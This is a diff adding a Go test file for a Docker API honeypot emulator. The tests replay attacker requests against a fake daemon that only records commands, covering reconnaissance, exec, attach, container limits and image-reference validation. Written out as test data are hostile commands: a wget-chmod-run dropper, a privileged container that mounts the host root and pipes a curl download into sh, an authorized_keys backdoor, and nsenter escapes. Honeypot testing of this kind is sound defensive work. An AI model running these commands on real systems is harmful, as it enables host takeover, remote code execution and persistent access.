@@ -1,0 +1,453 @@
+package dockerapi
+
+import (
+	"encoding/binary"
+	"encoding/json"
+	"maps"
+	"net/http"
+	"net/http/httptest"
+	"strconv"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/tstromberg/confuSSHion/pkg/webapp"
+)
+
+func testApp() *App {
+	boot := time.Now().Add(-72 * time.Hour)
+	return New(&Install{
+		Started: boot,
+		Engine: Engine{
+			Platform: "Docker Engine - Community", Version: "27.3.1", APIVersion: "1.47", MinAPIVersion: "1.24",
+			GitCommit: "41ca978", ClientCommit: "ce12230", GoVersion: "go1.22.7", BuildTime: boot.AddDate(0, -2, 0),
+		},
+		Hostname: "gpu-01", OS: "Ubuntu 24.04.5 LTS", OSVersion: "24.04", Kernel: "6.8.0-57-generic", Arch: "x86_64",
+		Images: []Image{
+			{Ref: "alpine:latest", Cmd: []string{"/bin/sh"}, Size: 7_800_000, Created: boot.AddDate(0, -1, 0)},
+			{Ref: "redis:7.4.5-alpine", Cmd: []string{"redis-server"}, Size: 41_000_000, Created: boot.AddDate(0, -2, 0)},
+		},
+		Containers: []Container{{
+			Name: "cache", Image: "redis:7.4.5-alpine", Cmd: []string{"docker-entrypoint.sh", "redis-server"}, IP: "172.17.0.2",
+			Created: boot.Add(time.Minute), Started: boot.Add(time.Minute), Comm: "redis-server", ShimPID: 900, PID: 921,
+			Ports: []PortMap{{HostIP: "127.0.0.1", HostPort: 6379, Port: 6379}},
+		}},
+		NCPU: 16, MemTotal: 64 << 30,
+	})
+}
+
+// recorder records the commands an App runs.
+type recorder struct {
+	mu   sync.Mutex
+	runs []string
+}
+
+func (r *recorder) run(method, user, cmd string) (stdout, stderr string) {
+	r.mu.Lock()
+	defer r.mu.Unlock()
+	r.runs = append(r.runs, method+"|"+user+"|"+cmd)
+	if cmd == "" {
+		return "", ""
+	}
+	return "ran: " + cmd + "\n", ""
+}
+
+func (r *recorder) all() []string {
+	r.mu.Lock()
+	defer r.mu.Unlock()
+	return append([]string(nil), r.runs...)
+}
+
+func do(a *App, rec *recorder, method, target, body string, hdr ...string) *httptest.ResponseRecorder {
+	req := httptest.NewRequest(method, target, strings.NewReader(body))
+	req.RemoteAddr = "203.0.113.9:40000"
+	for i := 0; i+1 < len(hdr); i += 2 {
+		req.Header.Set(hdr[i], hdr[i+1])
+	}
+	w := httptest.NewRecorder()
+	resp := a.Respond(req, []byte(body), rec.run)
+	if resp.Raw != nil {
+		w.Body.Write(resp.Raw)
+		return w
+	}
+	maps.Copy(w.Header(), resp.Header)
+	w.WriteHeader(cmpStatus(resp.Status))
+	w.Body.Write(resp.Body)
+	return w
+}
+
+func cmpStatus(s int) int {
+	if s == 0 {
+		return http.StatusOK
+	}
+	return s
+}
+
+func TestRecon(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	ping := do(a, rec, http.MethodGet, "/_ping", "")
+	if ping.Code != http.StatusOK || ping.Body.String() != "OK" || ping.Header().Get("Api-Version") != "1.47" ||
+		ping.Header().Get("Server") != "Docker/27.3.1 (linux)" || ping.Header().Get("Ostype") != "linux" {
+		t.Errorf("_ping = %d %q %v", ping.Code, ping.Body.String(), ping.Header())
+	}
+	var v struct {
+		Version, Arch, KernelVersion string
+		APIVersion                   string `json:"ApiVersion"`
+	}
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/v1.41/version", "").Body.Bytes(), &v); err != nil ||
+		v.Version != "27.3.1" || v.APIVersion != "1.47" || v.Arch != "amd64" || v.KernelVersion != "6.8.0-57-generic" {
+		t.Errorf("version = %+v, %v", v, err)
+	}
+	var info struct {
+		Containers, ContainersRunning, Images, NCPU int
+		Architecture, OperatingSystem               string
+		Warnings                                    []string
+	}
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/info", "").Body.Bytes(), &info); err != nil ||
+		info.ContainersRunning != 1 || info.Images != 2 || info.NCPU != 16 || info.Architecture != "x86_64" ||
+		len(info.Warnings) != 1 || !strings.Contains(info.Warnings[0], "without encryption") {
+		t.Errorf("info = %+v, %v", info, err)
+	}
+	for target, want := range map[string]string{
+		"/v1.12/version": "client version 1.12 is too old. Minimum supported API version is 1.24",
+		"/v1.99/version": "client version 1.99 is too new. Maximum supported API version is 1.47",
+		"/nope":          `{"message":"page not found"}`,
+	} {
+		if got := do(a, rec, http.MethodGet, target, ""); got.Code < 400 || !strings.Contains(got.Body.String(), want) {
+			t.Errorf("GET %s = %d %q, want %q", target, got.Code, got.Body.String(), want)
+		}
+	}
+	var cs []containerSummary
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/containers/json", "").Body.Bytes(), &cs); err != nil ||
+		len(cs) != 1 || cs[0].Names[0] != "/cache" || cs[0].State != "running" || cs[0].Ports[0].PublicPort != 6379 ||
+		cs[0].NetworkSettings.Networks["bridge"].IPAddress != "172.17.0.2" {
+		t.Errorf("containers = %+v, %v", cs, err)
+	}
+	if runs := rec.all(); len(runs) != 0 {
+		t.Errorf("recon recorded %q", runs)
+	}
+	if len(a.clients) != 0 {
+		t.Errorf("recon kept state for %d clients", len(a.clients))
+	}
+}
+
+// TestExecIntoRunningContainer follows AESDDoS's Docker tool: list the
+// containers, then exec the dropper in a running one.
+func TestExecIntoRunningContainer(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	created := do(a, rec, http.MethodPost, "/v1.24/containers/"+a.containerID("cache")[:12]+"/exec",
+		`{"AttachStdout":true,"AttachStderr":true,"Cmd":["sh","-c","wget -q http://198.51.100.7/x -O /tmp/x; chmod +x /tmp/x; /tmp/x"]}`)
+	var ex struct {
+		ID string `json:"Id"`
+	}
+	if err := json.Unmarshal(created.Body.Bytes(), &ex); created.Code != http.StatusCreated || err != nil || len(ex.ID) != 64 {
+		t.Fatalf("exec create = %d %q", created.Code, created.Body.String())
+	}
+	start := do(a, rec, http.MethodPost, "/v1.24/exec/"+ex.ID+"/start", `{"Detach":false,"Tty":false}`, "Upgrade", "tcp", "Connection", "Upgrade")
+	raw := start.Body.String()
+	head, payload, _ := strings.Cut(raw, "\r\n\r\n")
+	if !strings.HasPrefix(head, "HTTP/1.1 101 UPGRADED\r\nContent-Type: application/vnd.docker.raw-stream\r\n") ||
+		!strings.Contains(head, "Api-Version: 1.47") {
+		t.Errorf("exec start head = %q", head)
+	}
+	want := "ran: wget -q http://198.51.100.7/x -O /tmp/x; chmod +x /tmp/x; /tmp/x\n"
+	if len(payload) < 8 || payload[0] != 1 || int(binary.BigEndian.Uint32([]byte(payload[4:8]))) != len(want) || payload[8:] != want {
+		t.Errorf("exec start payload = %q", payload)
+	}
+	if again := do(a, rec, http.MethodPost, "/exec/"+ex.ID+"/start", `{}`); again.Code != http.StatusConflict {
+		t.Errorf("second exec start = %d", again.Code)
+	}
+	var inspect execInspect
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/exec/"+ex.ID+"/json", "").Body.Bytes(), &inspect); err != nil ||
+		inspect.ExitCode == nil || *inspect.ExitCode != 0 || inspect.ProcessConfig.Entrypoint != "sh" {
+		t.Errorf("exec inspect = %+v, %v", inspect, err)
+	}
+	if runs := rec.all(); len(runs) != 1 || runs[0] != "docker-exec|root|wget -q http://198.51.100.7/x -O /tmp/x; chmod +x /tmp/x; /tmp/x" {
+		t.Errorf("runs = %q", runs)
+	}
+}
+
+// TestCreateEscape follows the common privileged container that mounts the
+// host's root and chroots into it.
+func TestCreateEscape(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	if r := do(a, rec, http.MethodPost, "/containers/create", `{"Image":"kinsing/miner"}`); r.Code != http.StatusNotFound ||
+		!strings.Contains(r.Body.String(), "No such image: kinsing/miner:latest") {
+		t.Errorf("create of a missing image = %d %q", r.Code, r.Body.String())
+	}
+	body := `{"Image":"alpine","Cmd":["chroot","/mnt","/bin/sh","-c","curl -fsSL http://198.51.100.7/d.sh | sh"],` +
+		`"Env":["K=v 1"],"HostConfig":{"Binds":["/:/mnt"],"Privileged":true,"NetworkMode":"host"}}`
+	r := do(a, rec, http.MethodPost, "/containers/create?name=x1", body)
+	var created struct {
+		ID       string `json:"Id"`
+		Warnings []string
+	}
+	if err := json.Unmarshal(r.Body.Bytes(), &created); r.Code != http.StatusCreated || err != nil || created.Warnings == nil {
+		t.Fatalf("create = %d %q", r.Code, r.Body.String())
+	}
+	if dup := do(a, rec, http.MethodPost, "/containers/create?name=x1", body); dup.Code != http.StatusConflict {
+		t.Errorf("duplicate name = %d", dup.Code)
+	}
+	if s := do(a, rec, http.MethodPost, "/containers/x1/start", ""); s.Code != http.StatusNoContent {
+		t.Errorf("start = %d %q", s.Code, s.Body.String())
+	}
+	if s := do(a, rec, http.MethodPost, "/containers/"+created.ID[:8]+"/start", ""); s.Code != http.StatusNotModified {
+		t.Errorf("second start = %d", s.Code)
+	}
+	runs := rec.all()
+	if want := "docker-start|root|export K='v 1'; curl -fsSL http://198.51.100.7/d.sh | sh"; len(runs) != 2 || runs[0] != "docker-create|root|" || runs[1] != want {
+		t.Errorf("runs = %q, want create then %q", runs, want)
+	}
+	// Detached, its command runs on, as a miner's would.
+	var cs []containerSummary
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/containers/json", "").Body.Bytes(), &cs); err != nil || len(cs) != 2 ||
+		cs[0].Names[0] != "/x1" || cs[0].State != "running" || cs[0].HostConfig.NetworkMode != "host" || cs[0].Mounts[0].Source != "/" {
+		t.Errorf("containers = %+v, %v", cs, err)
+	}
+	logs := do(a, rec, http.MethodGet, "/containers/x1/logs?stdout=1&stderr=1", "")
+	if logs.Header().Get("Content-Type") != multiplexedStream || !strings.HasSuffix(logs.Body.String(), "ran: export K='v 1'; curl -fsSL http://198.51.100.7/d.sh | sh\n") {
+		t.Errorf("logs = %v %q", logs.Header(), logs.Body.String())
+	}
+	if rm := do(a, rec, http.MethodDelete, "/containers/x1", ""); rm.Code != http.StatusConflict {
+		t.Errorf("remove of a running container = %d", rm.Code)
+	}
+	if rm := do(a, rec, http.MethodDelete, "/containers/x1?force=1", ""); rm.Code != http.StatusNoContent {
+		t.Errorf("forced remove = %d", rm.Code)
+	}
+}
+
+// TestRunAttached follows docker run without -d: attach and wait before
+// start, then read the output and exit status.
+func TestRunAttached(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	if r := do(a, rec, http.MethodPost, "/v1.47/images/create?fromImage=busybox&tag=latest", ""); r.Code != http.StatusOK ||
+		!strings.Contains(r.Body.String(), `{"status":"Pulling from library/busybox","id":"latest"}`) ||
+		!strings.Contains(r.Body.String(), "Status: Downloaded newer image for busybox:latest") {
+		t.Fatalf("pull = %d %q", r.Code, r.Body.String())
+	}
+	if r := do(a, rec, http.MethodPost, "/images/create?fromImage=alpine", ""); !strings.Contains(r.Body.String(), "Image is up to date for alpine:latest") {
+		t.Errorf("pull of a present image = %q", r.Body.String())
+	}
+	r := do(a, rec, http.MethodPost, "/v1.47/containers/create", `{"Image":"busybox","Cmd":["id"],"AttachStdout":true}`)
+	var created struct {
+		ID string `json:"Id"`
+	}
+	if err := json.Unmarshal(r.Body.Bytes(), &created); err != nil || r.Code != http.StatusCreated {
+		t.Fatalf("create = %d %q", r.Code, r.Body.String())
+	}
+	var wg sync.WaitGroup
+	var attach, wait *httptest.ResponseRecorder
+	wg.Go(func() {
+		attach = do(a, rec, http.MethodPost, "/v1.47/containers/"+created.ID+"/attach?stream=1&stdout=1&stderr=1", "", "Upgrade", "tcp")
+	})
+	wg.Go(func() {
+		wait = do(a, rec, http.MethodPost, "/v1.47/containers/"+created.ID+"/wait?condition=next-exit", "")
+	})
+	for {
+		a.mu.Lock()
+		c := a.clients["203.0.113.9"].containers[created.ID]
+		ready := c.attached
+		a.mu.Unlock()
+		if ready {
+			break
+		}
+		time.Sleep(time.Millisecond)
+	}
+	time.Sleep(10 * time.Millisecond) // let the other request reach its wait too
+	if s := do(a, rec, http.MethodPost, "/v1.47/containers/"+created.ID+"/start", ""); s.Code != http.StatusNoContent {
+		t.Errorf("start = %d", s.Code)
+	}
+	wg.Wait()
+	if !strings.HasPrefix(attach.Body.String(), "HTTP/1.1 101 UPGRADED\r\nContent-Type: "+multiplexedStream) || !strings.HasSuffix(attach.Body.String(), "ran: id\n") {
+		t.Errorf("attach = %q", attach.Body.String())
+	}
+	if wait.Body.String() != "{\"StatusCode\":0}\n" {
+		t.Errorf("wait = %q", wait.Body.String())
+	}
+	var cs []containerSummary
+	_ = json.Unmarshal(do(a, rec, http.MethodGet, "/containers/json?all=true", "").Body.Bytes(), &cs) //nolint:errcheck // checked below
+	if len(cs) != 2 || cs[0].State != "exited" || !strings.HasPrefix(cs[0].Status, "Exited (0) ") {
+		t.Errorf("containers = %+v", cs)
+	}
+}
+
+func TestPersonaContainersPerClient(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	if r := do(a, rec, http.MethodPost, "/containers/cache/kill", ""); r.Code != http.StatusNoContent {
+		t.Errorf("kill = %d", r.Code)
+	}
+	if r := do(a, rec, http.MethodPost, "/containers/cache/kill", ""); r.Code != http.StatusConflict {
+		t.Errorf("second kill = %d", r.Code)
+	}
+	if r := do(a, rec, http.MethodPost, "/containers/cache/exec", `{"Cmd":["id"]}`); r.Code != http.StatusConflict {
+		t.Errorf("exec in a stopped container = %d", r.Code)
+	}
+	if r := do(a, rec, http.MethodDelete, "/containers/cache", ""); r.Code != http.StatusNoContent {
+		t.Errorf("remove = %d", r.Code)
+	}
+	if r := do(a, rec, http.MethodGet, "/containers/cache/json", ""); r.Code != http.StatusNotFound {
+		t.Errorf("inspect after remove = %d", r.Code)
+	}
+	// Another client still sees it running.
+	req := httptest.NewRequest(http.MethodGet, "/containers/json", http.NoBody)
+	req.RemoteAddr = "192.0.2.50:1234"
+	if body := string(a.Respond(req, nil, rec.run).Body); !strings.Contains(body, `"/cache"`) {
+		t.Errorf("other client's containers = %q", body)
+	}
+}
+
+func TestClientBound(t *testing.T) {
+	a := testApp()
+	now := time.Now()
+	a.mu.Lock()
+	defer a.mu.Unlock()
+	for i := range maxClients + 10 {
+		a.client(string(rune('a'+i%26))+strings.Repeat("x", i), now.Add(time.Duration(i)*time.Second))
+	}
+	if len(a.clients) != maxClients {
+		t.Errorf("clients = %d, want %d", len(a.clients), maxClients)
+	}
+	if _, ok := a.clients["a"]; ok {
+		t.Error("the least recently seen client was kept")
+	}
+}
+
+func TestShellCommand(t *testing.T) {
+	for _, tt := range []struct {
+		argv []string
+		env  []string
+		want string
+	}{
+		{[]string{"/bin/sh", "-c", "id; uname -a"}, nil, "id; uname -a"},
+		{[]string{"bash", "-ec", "id"}, nil, "id"},
+		{[]string{"chroot", "/host", "bash", "-c", "echo k >> /root/.ssh/authorized_keys"}, nil, "echo k >> /root/.ssh/authorized_keys"},
+		{[]string{"nsenter", "-t", "1", "-m", "-u", "-n", "-i", "--", "sh", "-c", "id"}, nil, "id"},
+		{[]string{"nsenter", "--target=1", "--mount", "chroot", "/mnt", "wget", "http://x/y z"}, nil, "wget 'http://x/y z'"},
+		{[]string{"echo", "it's"}, []string{"A=1", "bad-name=2", "B"}, `export A=1; echo 'it'\''s'`},
+		{[]string{"/bin/sh"}, nil, ""},
+		{[]string{"chroot", "/mnt"}, nil, ""},
+		{nil, nil, ""},
+	} {
+		if got := shellCommand(tt.argv, tt.env); got != tt.want {
+			t.Errorf("shellCommand(%q, %q) = %q, want %q", tt.argv, tt.env, got, tt.want)
+		}
+	}
+}
+
+func TestStrslice(t *testing.T) {
+	var cfg createConfig
+	if err := json.Unmarshal([]byte(`{"Image":"alpine","Cmd":"echo hi","Entrypoint":null}`), &cfg); err != nil ||
+		len(cfg.Cmd) != 1 || cfg.Cmd[0] != "echo hi" || cfg.Entrypoint != nil {
+		t.Errorf("cfg = %+v, %v", cfg, err)
+	}
+}
+
+func TestFormats(t *testing.T) {
+	for _, tt := range []struct {
+		d    time.Duration
+		want string
+	}{
+		{0, "Less than a second"},
+		{30 * time.Second, "30 seconds"},
+		{90 * time.Second, "About a minute"},
+		{3 * time.Hour, "3 hours"},
+		{11 * 24 * time.Hour, "11 days"},
+		{30 * 24 * time.Hour, "4 weeks"},
+		{90 * 24 * time.Hour, "3 months"},
+	} {
+		if got := humanDuration(tt.d); got != tt.want {
+			t.Errorf("humanDuration(%v) = %q, want %q", tt.d, got, tt.want)
+		}
+	}
+	if got := humanSize(7_800_000); got != "7.8MB" {
+		t.Errorf("humanSize = %q", got)
+	}
+	if got := humanSize(16_900_000_000); got != "16.9GB" {
+		t.Errorf("humanSize = %q", got)
+	}
+	if got := binarySize(65812480 * 1024); got != "62.76GiB" {
+		t.Errorf("binarySize = %q", got)
+	}
+	if got := normalizeRef("docker.io/library/alpine"); got != "alpine:latest" {
+		t.Errorf("normalizeRef = %q", got)
+	}
+	if remote, tag := splitRemote("ghcr.io/x/y:1"); remote != "x/y" || tag != "1" {
+		t.Errorf("splitRemote = %q %q", remote, tag)
+	}
+}
+
+func TestContainerBound(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	for i := range maxTotalContainers / maxContainers * 2 {
+		for range maxContainers {
+			req := httptest.NewRequest(http.MethodPost, "/containers/create", strings.NewReader(`{"Image":"alpine"}`))
+			req.RemoteAddr = "[2001:db8::" + strconv.Itoa(i) + "]:1"
+			a.Respond(req, []byte(`{"Image":"alpine"}`), rec.run)
+		}
+	}
+	a.mu.Lock()
+	defer a.mu.Unlock()
+	total := 0
+	for _, c := range a.clients {
+		total += len(c.containers)
+	}
+	if total > maxTotalContainers {
+		t.Errorf("kept %d containers, want at most %d", total, maxTotalContainers)
+	}
+}
+
+func TestImagePURL(t *testing.T) {
+	digest := "sha256:" + strings.Repeat("0a", 32)
+	for _, tt := range []struct{ ref, want string }{
+		{"alpine", "pkg:docker/alpine@latest"},
+		{"docker.io/library/redis:7.4.5-alpine", "pkg:docker/redis@7.4.5-alpine"},
+		{"kazutod/tene:ten", "pkg:docker/kazutod/tene@ten"},
+		{"ghcr.io/owner/img@" + digest, "pkg:docker/ghcr.io/owner/img@" + digest},
+		{"alpine:3.20@" + digest, "pkg:docker/alpine@" + digest},
+		{"203.0.113.9:5000/x/y:v1", "pkg:docker/203.0.113.9:5000/x/y@v1"},
+		{"registry.example.com:443/miner", "pkg:docker/registry.example.com:443/miner@latest"},
+		{"localhost:5000/miner", ""},
+		{"Localhost:5000/miner", ""},
+		{"[2001:db8::1]:5000/x", "pkg:docker/[2001:db8::1]:5000/x@latest"},
+		{"api.localhost/miner", ""},
+		{"10.0.0.5:5000/x/y:v1", ""},
+		{"127.0.0.1/x", ""},
+		{"169.254.169.254/x", ""},
+		{"[::1]:5000/x", ""},
+		{"[fd00::1]/x", ""},
+	} {
+		ref := normalizeRef(tt.ref)
+		if !validRef(ref) {
+			t.Errorf("validRef(%q) = false", ref)
+			continue
+		}
+		if got := imagePURL(ref); got != tt.want {
+			t.Errorf("imagePURL(%q) = %q, want %q", ref, got, tt.want)
+		}
+	}
+	for _, ref := range []string{
+		"Alpine", "MyUser/img", "LOCALHOST/miner", "[::1/x", "[zz::1]/x", "alpine:", "alpine:-x", "a//b", "a..b", "-a", "a b", "a@sha256:1234",
+		"x/y?purl=evil", "a:b:c", "a@md5:" + strings.Repeat("0", 32), "evil.test:80x/a", strings.Repeat("a", 256),
+	} {
+		if n := normalizeRef(ref); validRef(n) {
+			t.Errorf("validRef(%q) = true", n)
+		}
+	}
+}
+
+func TestPullNamesImage(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	pull := func(query string) webapp.Response {
+		req := httptest.NewRequest(http.MethodPost, "/v1.41/images/create?"+query, http.NoBody)
+		return a.Respond(req, nil, rec.run)
+	}
+	resp := pull("fromImage=kazutod%2Ftene&tag=ten")
+	if resp.Status != http.StatusOK || len(resp.Packages) != 1 || resp.Packages[0] != "pkg:docker/kazutod/tene@ten" {
+		t.Errorf("pull: status=%d packages=%q", resp.Status, resp.Packages)
+	}
+	resp = pull("fromImage=Kazutod%2FTene&tag=ten")
+	if resp.Status != http.StatusBadRequest || len(resp.Packages) != 0 || !strings.Contains(string(resp.Body), "invalid reference format") {
+		t.Errorf("bad pull: status=%d packages=%q body=%s", resp.Status, resp.Packages, resp.Body)
+	}
+}
